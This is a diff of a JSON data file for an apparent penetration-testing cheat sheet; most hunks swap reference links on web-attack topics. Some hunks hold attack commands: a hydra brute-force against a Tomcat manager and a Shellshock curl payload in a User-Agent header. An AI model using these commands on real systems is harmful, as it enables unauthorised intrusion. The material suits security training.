@@ -221,6 +221,13 @@
     "explanation": "Low-privilege flag on Windows",
     "note": "Prints no IP address, so add ipconfig. cmd.exe will not reliably expand a wildcard in the directory part of the path - substitute the real username if it errors."
    }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-43",
+    "title": "Capture proof flags",
+    "why": "the commands that actually capture the proof"
+   }
   ]
  },
  {
@@ -3096,6 +3103,10 @@
    {
     "label": "HackTricks – Web Methodology",
     "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/index.html"
+   },
+   {
+    "label": "Gobuster Vhost Mode",
+    "url": "https://github.com/OJ/gobuster#vhost-mode"
    }
   ],
   "guides": [
@@ -3201,12 +3212,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "PortSwigger – SQL Injection",
+    "url": "https://portswigger.net/web-security/sql-injection"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "PayloadsAllTheThings – SQLi",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/SQL%20Injection"
    }
   ],
   "tools": [
@@ -3340,12 +3351,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – LFI",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "PayloadsAllTheThings – LFI",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/File%20Inclusion"
    }
   ],
   "tools": [
@@ -3461,12 +3472,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – RFI",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "PayloadsAllTheThings – RFI",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/File%20Inclusion"
    }
   ],
   "tools": [
@@ -3576,12 +3587,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – Command Injection",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/command-injection.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "PortSwigger – OS Command Injection",
+    "url": "https://portswigger.net/web-security/os-command-injection"
    }
   ],
   "tools": [
@@ -3689,12 +3700,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – File Upload",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-upload/index.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "PayloadsAllTheThings – Upload",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Upload%20Insecure%20Files"
    }
   ],
   "tools": [
@@ -3794,12 +3805,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – WordPress",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/wordpress.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "HackTricks – Drupal",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/drupal.html"
    }
   ],
   "tools": [
@@ -3897,12 +3908,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – SSTI",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "PayloadsAllTheThings – SSTI",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Template%20Injection"
    }
   ],
   "tools": [
@@ -4000,12 +4011,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – XXE",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/xxe-xee-xml-external-entity.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "PortSwigger – XXE",
+    "url": "https://portswigger.net/web-security/xxe"
    }
   ],
   "tools": [
@@ -4105,12 +4116,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – Deserialization",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/deserialization/index.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "PayloadsAllTheThings – Deserialization",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Insecure%20Deserialization"
    }
   ],
   "tools": [
@@ -4216,12 +4227,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – Brute Force",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/brute-force.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "SecLists – Default Creds",
+    "url": "https://github.com/danielmiessler/SecLists/tree/master/Passwords/Default-Credentials"
    }
   ],
   "tools": [
@@ -4326,12 +4337,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – SSRF",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/ssrf-server-side-request-forgery/index.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "PortSwigger – SSRF",
+    "url": "https://portswigger.net/web-security/ssrf"
    }
   ],
   "tools": [
@@ -4422,12 +4433,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – Path Traversal",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "PortSwigger – Path Traversal",
+    "url": "https://portswigger.net/web-security/file-path-traversal"
    }
   ],
   "tools": [
@@ -4533,12 +4544,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – API Pentesting",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/web-api-pentesting.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "OWASP API Security Top 10",
+    "url": "https://owasp.org/API-Security/"
    }
   ],
   "tools": [
@@ -4641,12 +4652,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – JWT",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/hacking-jwt-json-web-tokens.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "PortSwigger – JWT Attacks",
+    "url": "https://portswigger.net/web-security/jwt"
    }
   ],
   "tools": [
@@ -4734,12 +4745,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Web Pentesting",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
+    "label": "HackTricks – Vhost Enum",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/index.html"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "Gobuster Vhost Mode",
+    "url": "https://github.com/OJ/gobuster#vhost-mode"
    }
   ],
   "tools": [
@@ -4835,12 +4846,12 @@
   ],
   "links": [
    {
-    "label": "PortSwigger – SQL Injection",
-    "url": "https://portswigger.net/web-security/sql-injection"
+    "label": "PortSwigger – UNION Attacks",
+    "url": "https://portswigger.net/web-security/sql-injection/union-attacks"
    },
    {
-    "label": "PayloadsAllTheThings – SQLi",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/SQL%20Injection"
+    "label": "PayloadsAllTheThings – MySQL",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SQL%20Injection/MySQL%20Injection.md"
    }
   ],
   "tools": [
@@ -4943,12 +4954,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – LFI",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
+    "label": "HackTricks – MSSQL Injection",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/sql-injection/mssql-injection.html"
    },
    {
-    "label": "PayloadsAllTheThings – LFI",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/File%20Inclusion"
+    "label": "PayloadsAllTheThings – MSSQL",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SQL%20Injection/MSSQL%20Injection.md"
    }
   ],
   "tools": [
@@ -5050,12 +5061,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – RFI",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
+    "label": "HackTricks – PostgreSQL Injection",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/sql-injection/postgresql-injection/index.html"
    },
    {
-    "label": "PayloadsAllTheThings – RFI",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/File%20Inclusion"
+    "label": "PayloadsAllTheThings – PostgreSQL",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SQL%20Injection/PostgreSQL%20Injection.md"
    }
   ],
   "tools": [
@@ -5153,12 +5164,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Command Injection",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/command-injection.html"
+    "label": "PortSwigger – Auth Bypass via SQLi",
+    "url": "https://portswigger.net/web-security/sql-injection/lab-login-bypass"
    },
    {
-    "label": "PortSwigger – OS Command Injection",
-    "url": "https://portswigger.net/web-security/os-command-injection"
+    "label": "PayloadsAllTheThings – Auth Bypass",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SQL%20Injection/SQL%20Injection%20Authentication%20Bypass.md"
    }
   ],
   "tools": [
@@ -5230,12 +5241,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – File Upload",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-upload/index.html"
+    "label": "PortSwigger – Blind SQLi",
+    "url": "https://portswigger.net/web-security/sql-injection/blind"
    },
    {
-    "label": "PayloadsAllTheThings – Upload",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Upload%20Insecure%20Files"
+    "label": "PayloadsAllTheThings – Blind SQLi",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SQL%20Injection/SQL%20Injection%20Blind.md"
    }
   ],
   "tools": [
@@ -5333,12 +5344,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – WordPress",
-    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/wordpress.html"
+    "label": "HackTricks – NoSQL Injection",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/nosql-injection.html"
    },
    {
-    "label": "HackTricks – Drupal",
-    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/drupal.html"
+    "label": "PayloadsAllTheThings – NoSQL",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/NoSQL%20Injection"
    }
   ],
   "tools": [
@@ -5422,12 +5433,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – SSTI",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html"
+    "label": "PayloadsAllTheThings – LFI Windows",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/Intruders/Windows-files.txt"
    },
    {
-    "label": "PayloadsAllTheThings – SSTI",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Template%20Injection"
+    "label": "HackTricks – LFI",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
    }
   ],
   "tools": [
@@ -5495,12 +5506,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – XXE",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/xxe-xee-xml-external-entity.html"
+    "label": "PayloadsAllTheThings – LFI Linux",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/Intruders/Linux-files.txt"
    },
    {
-    "label": "PortSwigger – XXE",
-    "url": "https://portswigger.net/web-security/xxe"
+    "label": "HackTricks – LFI",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
    }
   ],
   "tools": [
@@ -5572,12 +5583,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Deserialization",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/deserialization/index.html"
+    "label": "HackTricks – LFI to RCE",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/lfi2rce-via-php-sessions.html"
    },
    {
-    "label": "PayloadsAllTheThings – Deserialization",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Insecure%20Deserialization"
+    "label": "PHP Session Poisoning Writeup",
+    "url": "https://medium.com/@nyomanpradipta120/local-file-inclusion-vulnerability-cfd9e62d12cb"
    }
   ],
   "tools": [
@@ -5677,12 +5688,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Brute Force",
-    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/brute-force.html"
+    "label": "HackTricks – LFI to RCE via Logs",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
    },
    {
-    "label": "SecLists – Default Creds",
-    "url": "https://github.com/danielmiessler/SecLists/tree/master/Passwords/Default-Credentials"
+    "label": "Log Poisoning Guide",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#lfi-to-rce-via-controlled-log-file"
    }
   ],
   "tools": [
@@ -5788,12 +5799,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – SSRF",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/ssrf-server-side-request-forgery/index.html"
+    "label": "HackTricks – Upload Bypass",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-upload/index.html"
    },
    {
-    "label": "PortSwigger – SSRF",
-    "url": "https://portswigger.net/web-security/ssrf"
+    "label": "PayloadsAllTheThings – Upload Bypass",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Upload%20Insecure%20Files"
    }
   ],
   "tools": [
@@ -5904,12 +5915,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Path Traversal",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
+    "label": "HackTricks – IIS Upload",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/iis-internet-information-services.html"
    },
    {
-    "label": "PortSwigger – Path Traversal",
-    "url": "https://portswigger.net/web-security/file-path-traversal"
+    "label": "IIS Web Shell Upload",
+    "url": "https://medium.com/@cyb3r_w1z4rd/exploiting-iis-web-application-upload-vulnerability-70f2a7c7c137"
    }
   ],
   "tools": [
@@ -6006,12 +6017,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – API Pentesting",
-    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/web-api-pentesting.html"
+    "label": "HackTricks – SSTI Twig",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html"
    },
    {
-    "label": "OWASP API Security Top 10",
-    "url": "https://owasp.org/API-Security/"
+    "label": "PayloadsAllTheThings – Twig",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/PHP.md#twig"
    }
   ],
   "tools": [
@@ -6105,12 +6116,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – JWT",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/hacking-jwt-json-web-tokens.html"
+    "label": "PayloadsAllTheThings – SSTI ERB",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/Ruby.md"
    },
    {
-    "label": "PortSwigger – JWT Attacks",
-    "url": "https://portswigger.net/web-security/jwt"
+    "label": "HackTricks – SSTI",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html"
    }
   ],
   "tools": [
@@ -6211,12 +6222,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Vhost Enum",
-    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/index.html"
+    "label": "SSTI Detection Methodology",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html"
    },
    {
-    "label": "Gobuster Vhost Mode",
-    "url": "https://github.com/OJ/gobuster#vhost-mode"
+    "label": "PayloadsAllTheThings – SSTI",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Template%20Injection"
    }
   ],
   "tools": [
@@ -6315,12 +6326,12 @@
   ],
   "links": [
    {
-    "label": "PortSwigger – UNION Attacks",
-    "url": "https://portswigger.net/web-security/sql-injection/union-attacks"
+    "label": "PortSwigger – Blind XXE",
+    "url": "https://portswigger.net/web-security/xxe/blind"
    },
    {
-    "label": "PayloadsAllTheThings – MySQL",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SQL%20Injection/MySQL%20Injection.md"
+    "label": "PayloadsAllTheThings – XXE",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XXE%20Injection"
    }
   ],
   "tools": [
@@ -6421,12 +6432,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – MSSQL Injection",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/sql-injection/mssql-injection.html"
+    "label": "HackTricks – Bypass Filters",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/command-injection.html"
    },
    {
-    "label": "PayloadsAllTheThings – MSSQL",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SQL%20Injection/MSSQL%20Injection.md"
+    "label": "PayloadsAllTheThings – Cmd Injection",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection"
    }
   ],
   "tools": [
@@ -6526,12 +6537,12 @@
   ],
   "links": [
    {
-    "label": "PayloadsAllTheThings – PostgreSQL",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SQL%20Injection/PostgreSQL%20Injection.md"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "HackTricks – PostgreSQL Injection",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/sql-injection/postgresql-injection/index.html"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -6591,9 +6602,9 @@
     "explanation": "Read the version off the default page before anything else - it decides which manager paths and which exploits apply"
    },
    {
-    "cmd": "hydra -L /usr/share/seclists/Usernames/tomcat.txt -P /usr/share/seclists/Passwords/tomcat.txt http-get://$IP:8080/manager/html",
+    "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/tomcat-betterdefaultpasslist.txt http-get://$IP:8080/manager/html",
     "explanation": "Credential brute force against the manager when the default pairs fail",
-    "note": "The two wordlist paths in this command do not exist in current SecLists. The equivalent is /usr/share/seclists/Passwords/Default-Credentials/tomcat-betterdefaultpasslist.txt, which is a combined user:pass list, so it needs hydra's -C form rather than -L and -P. Check the paths with ls before you run it."
+    "note": "The separate Usernames/tomcat.txt and Passwords/tomcat.txt lists do not exist on current Kali. The shipped file is a combined login:pass list, which hydra reads with -C rather than -L/-P."
    }
   ],
   "conditional": {
@@ -6621,12 +6632,12 @@
   ],
   "links": [
    {
-    "label": "PortSwigger – Auth Bypass via SQLi",
-    "url": "https://portswigger.net/web-security/sql-injection/lab-login-bypass"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "PayloadsAllTheThings – Auth Bypass",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SQL%20Injection/SQL%20Injection%20Authentication%20Bypass.md"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -6712,12 +6723,12 @@
   ],
   "links": [
    {
-    "label": "PortSwigger – Blind SQLi",
-    "url": "https://portswigger.net/web-security/sql-injection/blind"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "PayloadsAllTheThings – Blind SQLi",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SQL%20Injection/SQL%20Injection%20Blind.md"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -6807,12 +6818,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – NoSQL Injection",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/nosql-injection.html"
+    "label": "HackTricks – WebDAV",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/put-method-webdav.html"
    },
    {
-    "label": "PayloadsAllTheThings – NoSQL",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/NoSQL%20Injection"
+    "label": "Cadaver Manual",
+    "url": "https://www.mankier.com/1/cadaver"
    }
   ],
   "tools": [
@@ -6884,8 +6895,9 @@
   "description": "Shellshock exploits Bash via CGI scripts. If /cgi-bin/ exists and contains .sh or .cgi scripts, inject the Shellshock payload in User-Agent or other HTTP headers.",
   "commands": [
    {
-    "cmd": "gobuster dir -u http://$IP/cgi-bin/ -w /usr/share/seclists/Discovery/Web-Content/CGIs.txt -x sh,cgi,pl -t 30",
-    "explanation": "Find the scripts. Shellshock needs a real script path, so this step is not optional"
+    "cmd": "gobuster dir -u http://$IP/cgi-bin/ -w /usr/share/seclists/Discovery/Web-Content/LEGACY-SERVICES/CGIs/CGIs.txt -x sh,cgi,pl -t 30",
+    "explanation": "Find the scripts. Shellshock needs a real script path, so this step is not optional",
+    "note": "SecLists moved this list under LEGACY-SERVICES/CGIs/."
    },
    {
     "cmd": "curl -H 'User-Agent: () { :; }; echo; /usr/bin/id' http://$IP/cgi-bin/script.sh",
@@ -6898,12 +6910,12 @@
   ],
   "links": [
    {
-    "label": "PayloadsAllTheThings – LFI Windows",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/Intruders/Windows-files.txt"
+    "label": "HackTricks – CGI",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/cgi.html"
    },
    {
-    "label": "HackTricks – LFI",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
+    "label": "Shellshock Exploit Guide",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/CVE%20Exploits/Shellshock.md"
    }
   ],
   "tools": [
@@ -6991,12 +7003,12 @@
   ],
   "links": [
    {
-    "label": "PayloadsAllTheThings – LFI Linux",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/Intruders/Linux-files.txt"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "HackTricks – LFI",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -7082,12 +7094,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – LFI to RCE",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/lfi2rce-via-php-sessions.html"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "PHP Session Poisoning Writeup",
-    "url": "https://medium.com/@nyomanpradipta120/local-file-inclusion-vulnerability-cfd9e62d12cb"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -7181,12 +7193,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – LFI to RCE via Logs",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "Log Poisoning Guide",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#lfi-to-rce-via-controlled-log-file"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -7271,12 +7283,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Upload Bypass",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-upload/index.html"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "PayloadsAllTheThings – Upload Bypass",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Upload%20Insecure%20Files"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -7358,12 +7370,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – IIS Upload",
-    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/iis-internet-information-services.html"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "IIS Web Shell Upload",
-    "url": "https://medium.com/@cyb3r_w1z4rd/exploiting-iis-web-application-upload-vulnerability-70f2a7c7c137"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -7440,12 +7452,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – SSTI Twig",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "PayloadsAllTheThings – Twig",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/PHP.md#twig"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -7530,12 +7542,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – SSTI Jinja2",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/jinja2-ssti.html"
+    "label": "HackTricks – WordPress",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/wordpress.html"
    },
    {
-    "label": "PayloadsAllTheThings – Jinja2",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/Python.md"
+    "label": "HackTricks – Brute Force",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/brute-force.html"
    }
   ],
   "tools": [
@@ -7618,12 +7630,12 @@
   ],
   "links": [
    {
-    "label": "PayloadsAllTheThings – SSTI ERB",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/Ruby.md"
+    "label": "HackTricks – WordPress",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/wordpress.html"
    },
    {
-    "label": "HackTricks – SSTI",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -7714,12 +7726,12 @@
   ],
   "links": [
    {
-    "label": "PayloadsAllTheThings – .NET SSTI",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/DotNet.md"
